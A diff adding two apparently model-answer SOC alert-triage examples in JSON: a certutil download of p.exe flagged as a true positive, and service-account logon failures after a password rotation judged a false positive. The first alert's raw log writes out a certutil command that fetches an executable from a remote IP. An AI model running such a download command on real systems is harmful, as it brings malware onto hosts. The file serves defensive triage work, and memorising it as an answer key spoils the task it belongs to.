@@ -1,0 +1,61 @@
+[
+  {
+    "alert": {
+      "alert_id": "EX1",
+      "timestamp": "2026-11-02T14:22:10Z",
+      "source": "Sysmon",
+      "rule_name": "LOLBin used to download file",
+      "host": "WS-OPS-033",
+      "user": "d.keller",
+      "src_ip": "10.0.40.33",
+      "raw_log": "Sysmon EventID=1 Image=C:\\Windows\\System32\\certutil.exe CommandLine=\"certutil.exe -urlcache -split -f http://198.51.100.88/p.exe C:\\Users\\Public\\p.exe\" ParentImage=C:\\Windows\\System32\\cmd.exe User=CORP\\d.keller IntegrityLevel=Medium"
+    },
+    "answer": {
+      "alert_id": "EX1",
+      "summary": "certutil.exe, a built-in Windows tool, was used on WS-OPS-033 by d.keller to download p.exe from 198.51.100.88 into C:\\Users\\Public. Attackers often abuse certutil this way to bring malware onto a host. The log does not show whether p.exe was executed.",
+      "activity_type": "Malware download",
+      "mitre_technique_id": "T1105",
+      "mitre_technique_name": "Ingress Tool Transfer",
+      "severity": "High",
+      "severity_reason": "A suspicious executable was downloaded with a known abuse technique, but execution is not confirmed in the log.",
+      "verdict": "true_positive",
+      "next_steps": [
+        "Check Sysmon EventID 1 on WS-OPS-033 for any process started from C:\\Users\\Public\\p.exe",
+        "Get the hash of p.exe and check it against threat intelligence",
+        "Search other hosts for connections to 198.51.100.88",
+        "Ask d.keller whether they ran this command"
+      ],
+      "escalate_to_l2": true,
+      "confidence": "High"
+    }
+  },
+  {
+    "alert": {
+      "alert_id": "EX2",
+      "timestamp": "2026-11-05T06:00:03Z",
+      "source": "Windows Security",
+      "rule_name": "Multiple failed logons for single account",
+      "host": "SRV-RPT-01",
+      "user": "svc_reporting",
+      "src_ip": "10.0.6.21",
+      "raw_log": "EventID=4625 Count=24 TimeWindow=02:00:00 Interval=5m TargetUserName=svc_reporting LogonType=5 IpAddress=- WorkstationName=SRV-RPT-01 SubStatus=0xC000006A Note=Password for svc_reporting rotated 2026-11-04 under change ticket CHG-0977"
+    },
+    "answer": {
+      "alert_id": "EX2",
+      "summary": "The service account svc_reporting failed to log on 24 times on SRV-RPT-01, exactly every 5 minutes, as a service (LogonType 5). Its password was rotated the day before under change CHG-0977, so a service on the server is most likely still using the old password.",
+      "activity_type": "Authorised activity",
+      "mitre_technique_id": "N/A",
+      "mitre_technique_name": "N/A",
+      "severity": "Low",
+      "severity_reason": "Regular, local service logon failures right after a documented password change point to a misconfiguration, not an attack.",
+      "verdict": "false_positive",
+      "next_steps": [
+        "Ask the server owner to update the stored password for svc_reporting on SRV-RPT-01",
+        "Confirm the failures stop after the update",
+        "Close the alert with a reference to CHG-0977"
+      ],
+      "escalate_to_l2": false,
+      "confidence": "High"
+    }
+  }
+]
